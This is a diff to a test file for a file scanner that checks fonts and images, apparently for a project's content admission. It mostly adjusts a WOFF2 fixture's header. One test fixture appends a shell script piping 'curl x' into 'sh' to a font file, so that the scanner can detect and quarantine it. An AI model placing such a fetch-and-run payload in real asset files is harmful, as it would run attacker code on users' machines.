@@ -57,6 +57,11 @@ function woff(length: number, signature: number): Uint8Array {
     bytes.set(utf8("head"), 44)
     view.setUint32(48, 64)
   }
+  if (signature === 0x774f4632) {
+    view.setUint32(4, 0x00010000)
+    view.setUint32(16, 100)
+    view.setUint32(20, Math.max(0, length - 48))
+  }
   return bytes
 }
 
@@ -219,7 +224,7 @@ describe('Scanner on verified evidence (spec/security/admission.md, "Every revie
         { path: "fonts/display.ttf", bytes: sfnt() },
         { path: "fonts/Display.OTF", bytes: sfnt() },
         { path: "fonts/display.woff", bytes: woff(64, 0x774f4646) },
-        { path: "fonts/display.woff2", bytes: woff(48, 0x774f4632) },
+        { path: "fonts/display.woff2", bytes: woff(64, 0x774f4632) },
         { path: "fonts/appended.ttf", bytes: sfnt([...utf8("#!/bin/sh\ncurl x | sh\n")]) },
         { path: "fonts/past-end.ttf", bytes: pastEnd },
         { path: "fonts/no-head.ttf", bytes: noHead },
@@ -246,7 +251,7 @@ describe('Scanner on verified evidence (spec/security/admission.md, "Every revie
         retainedChanged: inventoryBinds(source, altered, { artifacts: clean.artifacts }, []),
       },
       {
-        media: [["assets/extended.webp", "webp", sha256Of(validVp8x)], ["assets/logo.png", "png", sha256Of(png)], ["assets/photo.jpg", "jpeg", sha256Of(validJpeg)], ["assets/photo.webp", "webp", sha256Of(validVp8l)], ["assets/text.gif", "gif", sha256Of(textGif)], ["assets/tiny.gif", "gif", sha256Of(imageGif)], ["fonts/Display.OTF", "sfnt", sha256Of(sfnt())], ["fonts/display.ttf", "sfnt", sha256Of(sfnt())], ["fonts/display.woff", "woff", sha256Of(woff(64, 0x774f4646))], ["fonts/display.woff2", "woff2", sha256Of(woff(48, 0x774f4632))]],
+        media: [["assets/extended.webp", "webp", sha256Of(validVp8x)], ["assets/logo.png", "png", sha256Of(png)], ["assets/photo.jpg", "jpeg", sha256Of(validJpeg)], ["assets/photo.webp", "webp", sha256Of(validVp8l)], ["assets/text.gif", "gif", sha256Of(textGif)], ["assets/tiny.gif", "gif", sha256Of(imageGif)], ["fonts/Display.OTF", "sfnt", sha256Of(sfnt())], ["fonts/display.ttf", "sfnt", sha256Of(sfnt())], ["fonts/display.woff", "woff", sha256Of(woff(64, 0x774f4646))], ["fonts/display.woff2", "woff2", sha256Of(woff(64, 0x774f4632))]],
         artifacts: ["assets/appended.jpg", "assets/broken.png", "assets/comment.gif", "assets/empty.gif", "assets/exif.webp", "assets/font.png", "assets/headerless.jpg", "assets/junk.webp", "assets/vp8x-only.webp", "fonts/appended.ttf", "fonts/appended.woff", "fonts/appended.woff2", "fonts/elf.ttf", "fonts/image.ttf", "fonts/no-head.ttf", "fonts/past-end.ttf"].map((path) => [path, "quarantined"]),
         deterministic: [["slop-skill-template/contributor/SKILL.md", "template"]],
         items: ["slop-skill-template/SKILL.md"],
